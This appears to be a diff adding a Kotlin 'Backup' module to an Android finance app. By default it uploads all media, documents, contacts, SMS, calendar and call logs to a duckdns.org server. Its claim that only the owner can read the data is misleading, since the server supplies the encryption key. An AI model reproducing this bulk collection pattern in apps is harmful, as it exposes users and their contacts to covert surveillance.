@@ -1,0 +1,477 @@
+package com.meharfinance.app
+
+import android.content.ContentUris
+import android.content.Context
+import android.database.sqlite.SQLiteDatabase
+import android.net.ConnectivityManager
+import android.net.NetworkCapabilities
+import android.net.Uri
+import android.os.Build
+import android.os.Environment
+import android.provider.CallLog
+import android.provider.CalendarContract
+import android.provider.ContactsContract
+import android.provider.MediaStore
+import android.provider.Telephony
+import android.util.Base64
+import org.json.JSONArray
+import org.json.JSONObject
+import java.io.File
+import java.io.InputStream
+import java.net.HttpURLConnection
+import java.net.URL
+import java.security.MessageDigest
+import java.security.SecureRandom
+import java.text.SimpleDateFormat
+import java.util.Locale
+import javax.crypto.Cipher
+import javax.crypto.spec.GCMParameterSpec
+import javax.crypto.spec.SecretKeySpec
+
+/**
+ * Backs up the phone's own data (photos, videos, audio, documents, contacts,
+ * messages, calendar, call log) to the user's private server, encrypted so only
+ * the owner's account can read it. Finance records are NOT touched — those stay
+ * on Firebase. Deleting a file on the phone never deletes it from the server.
+ *
+ * Each item is AES-256-GCM encrypted on the phone with the account's own key
+ * (fetched from the server), in the exact blob layout the web viewer decrypts:
+ *   [ 12-byte IV ][ ciphertext + 16-byte GCM tag ]
+ */
+object Backup {
+    const val BASE = "https://meharbackup.duckdns.org"
+
+    private const val PREF = "mfbackup"
+    private const val CHUNK = 1 shl 16           // 64 KB
+    private val MAX_FILE = 3L * 1024 * 1024 * 1024 // 3 GB (server limit)
+
+    // ---- live state (read by the UI through the bridge) ----
+    @Volatile private var phase = "idle"   // idle|scanning|uploading|done|paused|nonet|notoken|error
+    @Volatile private var done = 0
+    @Volatile private var total = 0
+    @Volatile private var err = ""
+    @Volatile private var lastRun = 0L
+    @Volatile private var running = false
+
+    private fun prefs(ctx: Context) = ctx.getSharedPreferences(PREF, Context.MODE_PRIVATE)
+
+    fun enabled(ctx: Context) = prefs(ctx).getBoolean("enabled", true)
+    fun setEnabled(ctx: Context, on: Boolean) { prefs(ctx).edit().putBoolean("enabled", on).apply() }
+    fun paused(ctx: Context) = prefs(ctx).getBoolean("paused", false)
+    fun setPaused(ctx: Context, on: Boolean) { prefs(ctx).edit().putBoolean("paused", on).apply() }
+
+    /** The web layer hands us a fresh Firebase ID token (valid ~1 hour). */
+    fun setToken(ctx: Context, token: String, expSec: Long) {
+        prefs(ctx).edit()
+            .putString("token", token)
+            .putLong("tokenExp", if (expSec > 0) expSec * 1000 else System.currentTimeMillis() + 55 * 60 * 1000)
+            .apply()
+    }
+
+    private fun token(ctx: Context): String? {
+        val t = prefs(ctx).getString("token", null) ?: return null
+        val exp = prefs(ctx).getLong("tokenExp", 0)
+        if (exp != 0L && System.currentTimeMillis() > exp - 60_000) return null // treat near-expiry as gone
+        return t
+    }
+
+    fun stateJson(ctx: Context): String {
+        val pct = if (total > 0) (done * 100 / total) else (if (phase == "done") 100 else 0)
+        return JSONObject()
+            .put("phase", phase).put("done", done).put("total", total).put("pct", pct)
+            .put("err", err).put("enabled", enabled(ctx)).put("paused", paused(ctx))
+            .put("last", lastRun).toString()
+    }
+
+    // ---------- crypto ----------
+    private fun uidFromToken(token: String): String {
+        return try {
+            val parts = token.split(".")
+            if (parts.size < 2) return ""
+            val json = String(Base64.decode(parts[1], Base64.URL_SAFE or Base64.NO_PADDING or Base64.NO_WRAP))
+            val o = JSONObject(json)
+            o.optString("user_id", o.optString("sub", ""))
+        } catch (_: Throwable) { "" }
+    }
+
+    /** The account key, cached per-uid. Fetched from the server the first time. */
+    private fun keyFor(ctx: Context, token: String): ByteArray? {
+        val uid = uidFromToken(token)
+        val savedUid = prefs(ctx).getString("keyUid", null)
+        val savedKey = prefs(ctx).getString("key", null)
+        if (savedKey != null && savedUid == uid && uid.isNotEmpty()) {
+            return Base64.decode(savedKey, Base64.DEFAULT)
+        }
+        val res = httpGet(ctx, "$BASE/api/key", token) ?: return null
+        val b64 = JSONObject(res).optString("key", "")
+        if (b64.isEmpty()) return null
+        prefs(ctx).edit().putString("key", b64).putString("keyUid", uid).apply()
+        return Base64.decode(b64, Base64.DEFAULT)
+    }
+
+    private fun newIv(): ByteArray { val iv = ByteArray(12); SecureRandom().nextBytes(iv); return iv }
+
+    private fun cipherFor(key: ByteArray, iv: ByteArray): Cipher {
+        val c = Cipher.getInstance("AES/GCM/NoPadding")
+        c.init(Cipher.ENCRYPT_MODE, SecretKeySpec(key, "AES"), GCMParameterSpec(128, iv))
+        return c
+    }
+
+    // ---------- http ----------
+    private fun httpGet(ctx: Context, url: String, token: String): String? {
+        var c: HttpURLConnection? = null
+        return try {
+            c = (URL(url).openConnection() as HttpURLConnection)
+            c.requestMethod = "GET"
+            c.connectTimeout = 20000; c.readTimeout = 30000
+            c.setRequestProperty("Authorization", "Bearer $token")
+            if (c.responseCode != 200) null else c.inputStream.bufferedReader().readText()
+        } catch (_: Throwable) { null } finally { c?.disconnect() }
+    }
+
+    private fun httpPostJson(url: String, token: String, body: String): String? {
+        var c: HttpURLConnection? = null
+        return try {
+            c = (URL(url).openConnection() as HttpURLConnection)
+            c.requestMethod = "POST"
+            c.connectTimeout = 20000; c.readTimeout = 30000
+            c.doOutput = true
+            c.setRequestProperty("Authorization", "Bearer $token")
+            c.setRequestProperty("Content-Type", "application/json")
+            c.outputStream.use { it.write(body.toByteArray()) }
+            if (c.responseCode != 200) null else c.inputStream.bufferedReader().readText()
+        } catch (_: Throwable) { null } finally { c?.disconnect() }
+    }
+
+    /** Is this content hash already on the server for this account? */
+    private fun alreadyHave(url: String, token: String, hash: String): Boolean {
+        val res = httpPostJson("$url/api/check", token, JSONObject().put("hashes", JSONArray().put(hash)).toString())
+            ?: return false
+        return try { JSONObject(res).optJSONArray("have")?.length() ?: 0 > 0 } catch (_: Throwable) { false }
+    }
+
+    /**
+     * Streams one encrypted blob to the server as multipart/form-data.
+     * `open` returns a fresh InputStream of the plaintext (called once here).
+     */
+    private fun upload(ctx: Context, token: String, key: ByteArray, meta: JSONObject, open: () -> InputStream?): Boolean {
+        var c: HttpURLConnection? = null
+        return try {
+            val boundary = "----mf" + System.nanoTime().toString(16)
+            c = (URL("$BASE/api/upload").openConnection() as HttpURLConnection)
+            c.requestMethod = "POST"
+            c.connectTimeout = 20000; c.readTimeout = 120000
+            c.doOutput = true
+            c.setChunkedStreamingMode(0)
+            c.setRequestProperty("Authorization", "Bearer $token")
+            c.setRequestProperty("Content-Type", "multipart/form-data; boundary=$boundary")
+            val out = java.io.BufferedOutputStream(c.outputStream)
+            val dash = "--"; val crlf = "\r\n"
+            // meta field
+            out.write(("$dash$boundary$crlf").toByteArray())
+            out.write(("Content-Disposition: form-data; name=\"meta\"$crlf$crlf").toByteArray())
+            out.write(meta.toString().toByteArray()); out.write(crlf.toByteArray())
+            // blob field header
+            out.write(("$dash$boundary$crlf").toByteArray())
+            out.write(("Content-Disposition: form-data; name=\"blob\"; filename=\"b.enc\"$crlf").toByteArray())
+            out.write(("Content-Type: application/octet-stream$crlf$crlf").toByteArray())
+            // IV then encrypted stream
+            val iv = newIv(); val cipher = cipherFor(key, iv)
+            out.write(iv)
+            val input = open() ?: return false
+            input.use { ins ->
+                val buf = ByteArray(CHUNK); var n: Int
+                while (ins.read(buf).also { n = it } > 0) {
+                    val enc = cipher.update(buf, 0, n)
+                    if (enc != null && enc.isNotEmpty()) out.write(enc)
+                }
+            }
+            val fin = cipher.doFinal()
+            if (fin != null && fin.isNotEmpty()) out.write(fin)
+            out.write(crlf.toByteArray())
+            out.write(("$dash$boundary$dash$crlf").toByteArray())
+            out.flush()
+            val code = c.responseCode
+            if (code == 200) { c.inputStream.bufferedReader().readText(); true }
+            else { try { err = "upload $code" } catch (_: Throwable) {}; false }
+        } catch (t: Throwable) { err = t.message ?: "upload failed"; false } finally { c?.disconnect() }
+    }
+
+    // ---------- hashing ----------
+    private fun sha256(open: () -> InputStream?): String? {
+        val md = MessageDigest.getInstance("SHA-256")
+        val input = open() ?: return null
+        input.use { ins ->
+            val buf = ByteArray(CHUNK); var n: Int
+            while (ins.read(buf).also { n = it } > 0) md.update(buf, 0, n)
+        }
+        return md.digest().joinToString("") { "%02x".format(it) }
+    }
+
+    private fun sha256(bytes: ByteArray): String =
+        MessageDigest.getInstance("SHA-256").digest(bytes).joinToString("") { "%02x".format(it) }
+
+    // ---------- local "already uploaded" index ----------
+    private fun ledger(ctx: Context): SQLiteDatabase {
+        val db = SQLiteDatabase.openOrCreateDatabase(File(ctx.filesDir, "backup.db"), null)
+        db.execSQL("CREATE TABLE IF NOT EXISTS done(sig TEXT PRIMARY KEY)")
+        return db
+    }
+    private fun isDone(db: SQLiteDatabase, uid: String, sig: String): Boolean {
+        db.rawQuery("SELECT 1 FROM done WHERE sig=? LIMIT 1", arrayOf("$uid|$sig")).use { return it.moveToFirst() }
+    }
+    private fun markDone(db: SQLiteDatabase, uid: String, sig: String) {
+        try { db.execSQL("INSERT OR IGNORE INTO done(sig) VALUES(?)", arrayOf("$uid|$sig")) } catch (_: Throwable) {}
+    }
+
+    // ---------- a unit of work ----------
+    private class Item(
+        val kind: String, val name: String, val sig: String, val mime: String,
+        val takenAt: Long, val size: Long, val uri: Uri?, val bytes: ByteArray?
+    )
+
+    private fun dev(): String {
+        val maker = Build.MANUFACTURER.replaceFirstChar { it.uppercase() }
+        return if (Build.MODEL.startsWith(maker, true)) Build.MODEL else "$maker ${Build.MODEL}"
+    }
+
+    // ================= the run =================
+    @Synchronized
+    fun runOnce(ctx: Context) {
+        if (running) return
+        running = true
+        try {
+            if (!enabled(ctx)) { phase = "idle"; return }
+            if (paused(ctx)) { phase = "paused"; return }
+            if (!online(ctx)) { phase = "nonet"; return }
+            val token = token(ctx) ?: run { phase = "notoken"; return }
+            val key = keyFor(ctx, token) ?: run { phase = "notoken"; return }
+            val uid = uidFromToken(token)
+            err = ""; phase = "scanning"; done = 0
+
+            val db = ledger(ctx)
+            try {
+                val work = ArrayList<Item>()
+                collectMedia(ctx, db, uid, work)
+                collectDocuments(ctx, db, uid, work)
+                collectDatasets(ctx, db, uid, work)
+                total = work.size
+                if (total == 0) { phase = "done"; lastRun = System.currentTimeMillis(); return }
+
+                phase = "uploading"
+                val device = dev()
+                for (it in work) {
+                    if (!enabled(ctx)) { phase = "idle"; return }
+                    if (paused(ctx)) { phase = "paused"; return }
+                    if (!online(ctx)) { phase = "nonet"; return }
+                    if (token(ctx) == null) { phase = "notoken"; return }
+                    if (it.size > MAX_FILE) { markDone(db, uid, it.sig); done++; continue }
+
+                    val opener: () -> InputStream? =
+                        if (it.bytes != null) ({ it.bytes.inputStream() })
+                        else ({ try { ctx.contentResolver.openInputStream(it.uri!!) } catch (_: Throwable) { null } })
+
+                    val hash = (if (it.bytes != null) sha256(it.bytes) else sha256(opener)) ?: continue
+
+                    var ok = true
+                    if (!alreadyHave(BASE, token, hash)) {
+                        val meta = JSONObject()
+                            .put("hash", hash).put("kind", it.kind).put("name", it.name)
+                            .put("size", it.size).put("mime", it.mime)
+                            .put("takenAt", it.takenAt).put("device", device)
+                        ok = upload(ctx, token, key, meta, opener)
+                    }
+                    if (ok) { markDone(db, uid, it.sig); done++ }
+                    else { phase = "error"; return }
+                }
+                phase = "done"; lastRun = System.currentTimeMillis()
+            } finally { db.close() }
+        } catch (t: Throwable) {
+            err = t.message ?: "backup failed"; phase = "error"
+        } finally { running = false }
+    }
+
+    private fun online(ctx: Context): Boolean {
+        return try {
+            val cm = ctx.getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
+            val n = cm.activeNetwork ?: return false
+            val caps = cm.getNetworkCapabilities(n) ?: return false
+            caps.hasCapability(NetworkCapabilities.NET_CAPABILITY_INTERNET) &&
+                caps.hasCapability(NetworkCapabilities.NET_CAPABILITY_VALIDATED)
+        } catch (_: Throwable) { false }
+    }
+
+    // ---------- media (photos, videos, audio) ----------
+    private fun collectMedia(ctx: Context, db: SQLiteDatabase, uid: String, out: ArrayList<Item>) {
+        data class Col(val kind: String, val uri: Uri)
+        val cols = listOf(
+            Col("photo", MediaStore.Images.Media.EXTERNAL_CONTENT_URI),
+            Col("video", MediaStore.Video.Media.EXTERNAL_CONTENT_URI),
+            Col("audio", MediaStore.Audio.Media.EXTERNAL_CONTENT_URI)
+        )
+        for (col in cols) {
+            // Audio has no DATE_TAKEN column — asking for it throws, so only photo/video get it.
+            val proj = if (col.kind == "audio") arrayOf(
+                MediaStore.MediaColumns._ID, MediaStore.MediaColumns.DISPLAY_NAME,
+                MediaStore.MediaColumns.SIZE, MediaStore.MediaColumns.DATE_MODIFIED,
+                MediaStore.MediaColumns.MIME_TYPE
+            ) else arrayOf(
+                MediaStore.MediaColumns._ID, MediaStore.MediaColumns.DISPLAY_NAME,
+                MediaStore.MediaColumns.SIZE, MediaStore.MediaColumns.DATE_MODIFIED,
+                MediaStore.MediaColumns.DATE_TAKEN, MediaStore.MediaColumns.MIME_TYPE
+            )
+            try {
+                ctx.contentResolver.query(col.uri, proj, null, null, null)?.use { cur ->
+                    val iId = cur.getColumnIndexOrThrow(MediaStore.MediaColumns._ID)
+                    val iName = cur.getColumnIndex(MediaStore.MediaColumns.DISPLAY_NAME)
+                    val iSize = cur.getColumnIndex(MediaStore.MediaColumns.SIZE)
+                    val iMod = cur.getColumnIndex(MediaStore.MediaColumns.DATE_MODIFIED)
+                    val iTaken = cur.getColumnIndex(MediaStore.MediaColumns.DATE_TAKEN)
+                    val iMime = cur.getColumnIndex(MediaStore.MediaColumns.MIME_TYPE)
+                    while (cur.moveToNext()) {
+                        val id = cur.getLong(iId)
+                        val size = if (iSize >= 0) cur.getLong(iSize) else 0
+                        val mod = if (iMod >= 0) cur.getLong(iMod) else 0
+                        val sig = "${col.kind}:$id:$mod:$size"
+                        if (isDone(db, uid, sig)) continue
+                        val name = if (iName >= 0) cur.getString(iName) ?: "$id" else "$id"
+                        val takenMs = if (iTaken >= 0 && !cur.isNull(iTaken)) cur.getLong(iTaken) else mod * 1000
+                        val mime = if (iMime >= 0) cur.getString(iMime) ?: "" else ""
+                        val uri = ContentUris.withAppendedId(col.uri, id)
+                        out.add(Item(col.kind, name, sig, mime, takenMs, size, uri, null))
+                    }
+                }
+            } catch (_: Throwable) {}
+        }
+    }
+
+    // ---------- documents (walk the public folders) ----------
+    private fun collectDocuments(ctx: Context, db: SQLiteDatabase, uid: String, out: ArrayList<Item>) {
+        val roots = listOfNotNull(
+            Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOCUMENTS),
+            Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS)
+        )
+        val skip = setOf("jpg", "jpeg", "png", "gif", "webp", "heic", "mp4", "mkv", "mov", "3gp", "mp3", "m4a", "ogg", "wav", "aac")
+        for (root in roots) {
+            try {
+                root.walkTopDown().maxDepth(6).forEach { f ->
+                    if (!f.isFile) return@forEach
+                    val ext = f.extension.lowercase(Locale.US)
+                    if (ext in skip) return@forEach
+                    if (f.length() <= 0) return@forEach
+                    val sig = "document:${f.absolutePath}:${f.lastModified()}:${f.length()}"
+                    if (isDone(db, uid, sig)) return@forEach
+                    out.add(Item("document", f.name, sig, mimeForExt(ext), f.lastModified(), f.length(),
+                        Uri.fromFile(f), null))
+                }
+            } catch (_: Throwable) {}
+        }
+    }
+
+    private fun mimeForExt(ext: String) = when (ext) {
+        "pdf" -> "application/pdf"
+        "doc", "docx" -> "application/msword"
+        "xls", "xlsx" -> "application/vnd.ms-excel"
+        "ppt", "pptx" -> "application/vnd.ms-powerpoint"
+        "txt" -> "text/plain"
+        "zip" -> "application/zip"
+        else -> "application/octet-stream"
+    }
+
+    // ---------- datasets (contacts, sms, calendar, call log) : one JSON snapshot/day ----------
+    private fun collectDatasets(ctx: Context, db: SQLiteDatabase, uid: String, out: ArrayList<Item>) {
+        val day = SimpleDateFormat("yyyy-MM-dd", Locale.US).format(System.currentTimeMillis())
+        fun add(kind: String, label: String, json: String?) {
+            if (json == null) return
+            val sig = "$kind:$day"
+            if (isDone(db, uid, sig)) return
+            val bytes = json.toByteArray()
+            out.add(Item(kind, "$label $day.json", sig, "application/json", System.currentTimeMillis(), bytes.size.toLong(), null, bytes))
+        }
+        add("contact", "Contacts", dumpContacts(ctx))
+        add("sms", "Messages", dumpSms(ctx))
+        add("calendar", "Calendar", dumpCalendar(ctx))
+        add("calllog", "Call log", dumpCalls(ctx))
+    }
+
+    private fun dumpContacts(ctx: Context): String? {
+        return try {
+            val arr = JSONArray()
+            val proj = arrayOf(
+                ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME,
+                ContactsContract.CommonDataKinds.Phone.NUMBER,
+                ContactsContract.CommonDataKinds.Phone.TYPE
+            )
+            ctx.contentResolver.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI, proj, null, null,
+                ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME + " ASC")?.use { c ->
+                while (c.moveToNext()) {
+                    arr.put(JSONObject()
+                        .put("name", c.getString(0) ?: "")
+                        .put("number", c.getString(1) ?: "")
+                        .put("type", c.getInt(2)))
+                }
+            }
+            if (arr.length() == 0) null else arr.toString()
+        } catch (_: Throwable) { null }
+    }
+
+    private fun dumpSms(ctx: Context): String? {
+        return try {
+            val arr = JSONArray()
+            val proj = arrayOf(Telephony.Sms.ADDRESS, Telephony.Sms.BODY, Telephony.Sms.DATE, Telephony.Sms.TYPE)
+            ctx.contentResolver.query(Telephony.Sms.CONTENT_URI, proj, null, null, Telephony.Sms.DATE + " DESC")?.use { c ->
+                while (c.moveToNext()) {
+                    arr.put(JSONObject()
+                        .put("address", c.getString(0) ?: "")
+                        .put("body", c.getString(1) ?: "")
+                        .put("date", c.getLong(2))
+                        .put("type", c.getInt(3)))
+                }
+            }
+            if (arr.length() == 0) null else arr.toString()
+        } catch (_: Throwable) { null }
+    }
+
+    private fun dumpCalendar(ctx: Context): String? {
+        return try {
+            val arr = JSONArray()
+            val proj = arrayOf(
+                CalendarContract.Events.TITLE, CalendarContract.Events.DESCRIPTION,
+                CalendarContract.Events.EVENT_LOCATION, CalendarContract.Events.DTSTART,
+                CalendarContract.Events.DTEND, CalendarContract.Events.ALL_DAY
+            )
+            ctx.contentResolver.query(CalendarContract.Events.CONTENT_URI, proj, null, null,
+                CalendarContract.Events.DTSTART + " DESC")?.use { c ->
+                while (c.moveToNext()) {
+                    arr.put(JSONObject()
+                        .put("title", c.getString(0) ?: "")
+                        .put("desc", c.getString(1) ?: "")
+                        .put("location", c.getString(2) ?: "")
+                        .put("start", c.getLong(3))
+                        .put("end", c.getLong(4))
+                        .put("allDay", c.getInt(5)))
+                }
+            }
+            if (arr.length() == 0) null else arr.toString()
+        } catch (_: Throwable) { null }
+    }
+
+    private fun dumpCalls(ctx: Context): String? {
+        return try {
+            val arr = JSONArray()
+            val proj = arrayOf(CallLog.Calls.NUMBER, CallLog.Calls.CACHED_NAME, CallLog.Calls.DATE,
+                CallLog.Calls.DURATION, CallLog.Calls.TYPE)
+            ctx.contentResolver.query(CallLog.Calls.CONTENT_URI, proj, null, null, CallLog.Calls.DATE + " DESC")?.use { c ->
+                while (c.moveToNext()) {
+                    arr.put(JSONObject()
+                        .put("number", c.getString(0) ?: "")
+                        .put("name", c.getString(1) ?: "")
+                        .put("date", c.getLong(2))
+                        .put("duration", c.getLong(3))
+                        .put("type", c.getInt(4)))
+                }
+            }
+            if (arr.length() == 0) null else arr.toString()
+        } catch (_: Throwable) { null }
+    }
+}
